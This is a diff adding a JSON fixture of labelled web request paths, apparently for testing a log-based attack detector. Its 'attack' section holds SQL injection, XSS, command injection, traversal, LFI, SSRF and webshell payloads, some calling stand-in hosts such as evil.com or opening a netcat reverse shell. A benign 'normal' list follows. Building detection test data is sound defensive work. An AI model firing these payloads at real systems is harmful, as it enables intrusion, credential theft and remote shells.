@@ -1,0 +1,136 @@
+{
+  "version": 1,
+  "attack": {
+    "sqli": [
+      "/api/user?id=1 UNION SELECT password FROM users",
+      "/api/user?id=1 union all select null,null,null",
+      "/item?id=1' OR '1'='1",
+      "/api/list?page=1 AND 1=1--",
+      "/search?q=1 AND SLEEP(5)--",
+      "/api/v1/news?id=1 AND BENCHMARK(5000000,MD5(1))",
+      "/product?id=1 AND extractvalue(1,concat(0x7e,(SELECT version())))",
+      "/api/user?id=1 AND updatexml(1,concat(0x7e,user()),1)",
+      "/news?id=1 UNION SELECT 1,table_name FROM information_schema.tables",
+      "/api/list?id=1 UNION ALL SELECT load_file('/etc/passwd')",
+      "/download.php?id=1 INTO OUTFILE '/var/www/shell.php'",
+      "/api/user?id=(SELECT 1 FROM mysql.user LIMIT 1)"
+    ],
+    "xss": [
+      "/search?q=<script>alert(1)</script>",
+      "/search?q=<img src=x onerror=alert(1)>",
+      "/comment?content=<svg onload=alert(1)>",
+      "/redirect?url=javascript:alert(document.cookie)",
+      "/page?x=<body onload=alert(1)>",
+      "/search?q=<script src=//evil.com/x.js></script>",
+      "/comment?c=<img src=1 onerror=fetch('//x/'+document.cookie)>",
+      "/api/echo?text=<svg/onload=prompt(1)>"
+    ],
+    "cmdi": [
+      "/api/ping?host=127.0.0.1;cat /etc/passwd",
+      "/debug?id=1|whoami",
+      "/run?cmd=ls;id",
+      "/api/exec?arg=&(whoami)",
+      "/tool?ip=1.1.1.1%0aid",
+      "/api/dl?src=x && wget http://evil.com/x.sh",
+      "/ping?host=1;nc -e /bin/bash 1.2.3.4 4444",
+      "/api/test?cmd=uname -a;pwd"
+    ],
+    "traversal": [
+      "/download?file=../../../../etc/passwd",
+      "/static/..%2f..%2f..%2fetc%2fshadow",
+      "/get?path=..\\..\\..\\windows\\win.ini",
+      "/api/file?f=../../etc/shadow",
+      "/read?name=....//....//etc/passwd",
+      "/assets/../../../../boot.ini",
+      "/view?tpl=../../etc/hosts",
+      "/api/export?file=c:\\windows\\win.ini"
+    ],
+    "lfi": [
+      "/index.php?page=php://input",
+      "/load.php?file=php://filter/convert.base64-encode/resource=index.php",
+      "/api/read?uri=php://fd/1",
+      "/inc.php?tpl=data://text/plain,<?php system(1);?>",
+      "/preview?src=phar:///tmp/x.phar",
+      "/api/fetch?u=file:///etc/passwd"
+    ],
+    "webshell": [
+      "/c99.php",
+      "/shell.php?cmd=ls",
+      "/uploads/wso.php",
+      "/b374k.php",
+      "/r57.asp",
+      "/alfa.php",
+      "/images/webshell.jsp",
+      "/api/shell.aspx?exec=ipconfig",
+      "/a.php?eval=base64_decode()"
+    ],
+    "ssrf": [
+      "/api/fetch?url=http://169.254.169.254/latest/meta-data/",
+      "/proxy?target=http://127.0.0.1:8080/admin",
+      "/api/import?u=http://localhost:6379/",
+      "/callback?to=http://10.0.0.5:8899/",
+      "/fetch?uri=gopher://127.0.0.1:6379/_info",
+      "/api/img?src=http://192.168.1.10:9000/"
+    ],
+    "sensitive": [
+      "/.env",
+      "/.git/config",
+      "/.git/HEAD",
+      "/web.config",
+      "/.aws/credentials",
+      "/.ssh/id_rsa",
+      "/database.sql",
+      "/site.bak",
+      "/phpinfo.php",
+      "/backup.zip",
+      "/tomcat-users.xml"
+    ],
+    "scan": [
+      "/wp-admin/setup.php",
+      "/wp-login.php",
+      "/phpmyadmin/index.php",
+      "/administrator/index.php",
+      "/manager/html",
+      "/jmx-console/",
+      "/actuator/env",
+      "/druid/index.html",
+      "/solr/admin/cores",
+      "/cgi-bin/test.cgi"
+    ],
+    "rce_known": [
+      "/index.php?s=think\\app/invokefunction&function=call_user_func_array",
+      "/wls-wsat/CoordinatorPortType",
+      "/jmx-console/HtmlAdaptor?action=inspectMBean",
+      "/vendor/phpunit/phpunit/src/util/php/eval-stdin.php",
+      "/monitoring?format=json&memory=on (javamelody)",
+      "/axis2/services/ListServices",
+      "/struts2-showcase/order.action?ognl=1",
+      "/actuator/gateway/routes (spring cloud snakeyaml)"
+    ],
+    "scan_tool": [
+      {"url": "/admin", "ua": "sqlmap/1.5"},
+      {"url": "/index.php", "ua": "Nikto/2.1.6"},
+      {"url": "/", "ua": "masscan/1.0"},
+      {"url": "/wp-content", "ua": "gobuster/3.1"},
+      {"url": "/backup", "ua": "dirsearch/2.0"},
+      {"url": "/api", "ua": "nmap scripting engine"},
+      {"url": "/login", "ua": "wfuzz/2.4"}
+    ]
+  },
+  "normal": [
+    "/index.html", "/about.html", "/api/v1/user?id=42", "/api/v1/list?page=2",
+    "/static/app.js", "/static/style.css", "/static/logo.png", "/favicon.ico",
+    "/products/18", "/news/33", "/login", "/api/v1/login",
+    "/search?q=keyword", "/api/v1/order/77", "/download/setup.exe", "/robots.txt",
+    "/api/v1/comment/9", "/docs/index.md", "/help/faq", "/api/v1/profile",
+    "/category/electronics?page=3", "/cart/add", "/api/v1/address/4",
+    "/static/vendor/jquery.min.js", "/static/img/banner.jpg", "/uploads/report.pdf",
+    "/blog/post/how-to-write-logs", "/api/v1/stats?range=7d", "/health", "/version",
+    "/api/v1/settings", "/sitemap.xml", "/mobile/index.html", "/en/products",
+    "/api/v1/search?q=log+analyzer", "/forum/thread/123", "/news/tag/security",
+    "/static/fonts/inter.woff2", "/api/v1/upload/token-check", "/about/team",
+    "/careers/jobs/1", "/contact", "/api/v1/message/list", "/privacy",
+    "/terms", "/static/css/print.css", "/api/v1/notification/2",
+    "/press/release/2026", "/api/v1/order/list?page=1", "/product/compare?id=1&id=2"
+  ]
+}
